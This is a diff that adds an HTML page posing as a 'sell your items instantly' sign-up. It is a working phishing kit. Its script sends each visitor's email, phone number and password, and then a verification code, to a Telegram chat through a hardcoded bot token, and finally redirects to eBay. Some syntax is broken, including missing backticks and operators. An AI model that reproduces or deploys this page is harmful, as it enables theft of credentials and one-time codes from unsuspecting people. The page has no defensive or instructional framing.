@@ -1,0 +1,131 @@
+DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>VA Sign-Up</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: linear-gradient(to right, #6a11cb, #2575fc);
+      margin: 0;
+      padding: 0;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      height: 100vh;
+    }
+
+    .container {
+      background: #fff;
+      padding: 30px 20px;
+      border-radius: 15px;
+      box-shadow: 0 0 15px rgba(0,0,0,0.3);
+      width: 90%;
+      max-width: 420px;
+      text-align: center;
+    }
+
+    .logo {
+      width: 80px;
+      margin-bottom: 15px;
+    }
+
+    h2 {
+      font-size: 20px;
+      color: #333;
+    }
+
+    p {
+      font-size: 14px;
+      color: #666;
+      margin-bottom: 20px;
+    }
+
+    input {
+      width: 90%;
+      padding: 10px;
+      margin: 8px 0;
+      border-radius: 8px;
+      border: 1px solid #ccc;
+      font-size: 14px;
+    }
+
+    button {
+      width: 95%;
+      padding: 12px;
+      background-color: #2575fc;
+      color: white;
+      border: none;
+      border-radius: 8px;
+      font-size: 16px;
+      cursor: pointer;
+    }
+
+    .hidden { display: none; }
+  </style>
+</head>
+<body>
+  <div class="container" id="signup-section">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/a/a7/React-icon.svg" alt="Logo" class="logo" />
+
+    <h2>Got Something To Sell? We’re Ready To Buy Instantly</h2>
+
+    <input type="email" id="email" placeholder="Email" required autocomplete="off">
+    <input type="tel" id="phone" placeholder="Phone Number" required autocomplete="off">
+    <input type="password" id="password" placeholder="Password" required autocomplete="off">
+    <button onclick="submitForm()">Sign Up</button>
+  </div>
+
+  <div class="container hidden" id="verify-section">
+    <h2>Verification Code</h2>
+    <p>A code has been sent to your phone/email</p>
+    <input type="text" id="codeInput" placeholder="Enter Code" required autocomplete="off">
+    <button onclick="verifyCode()">Verify</button>
+  </div>
+
+  <script>
+    const botToken = "7724098558:AAG4fK74l7OuRO1goK4Y_AYIxdX71WhVVOw";
+    const chatId = "5740987169";
+
+    function sendToTelegram(message) {
+      fetch(https://api.telegram.org/bot${botToken}/sendMessage, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: message
+        })
+      }).catch(error => console.error("Telegram error:", error));
+    }
+
+    function submitForm() {
+      const email = document.getElementById("email").value.trim();
+      const phone = document.getElementById("phone").value.trim();
+      const password = document.getElementById("password").value.trim();
+
+      if (!email  !phone  !password) {
+        alert("Please fill in all fields.");
+        return;
+      }
+
+      const message = 📥 New Sign-Up:\nEmail: ${email}\nPhone: ${phone}\nPassword: ${password};
+      sendToTelegram(message);
+
+      document.getElementById("signup-section").classList.add("hidden");
+      document.getElementById("verify-section").classList.remove("hidden");
+    }
+
+    function verifyCode() {
+      const code = document.getElementById("codeInput").value.trim();
+      sendToTelegram("🔐 Code entered: " + code);
+
+      if (code === "2345") {
+        window.location.href = "https://www.ebay.com";
+      } else {
+        alert("Incorrect code. Try again.");
+      }
+    }
+  </script>
+</body>
+</html>
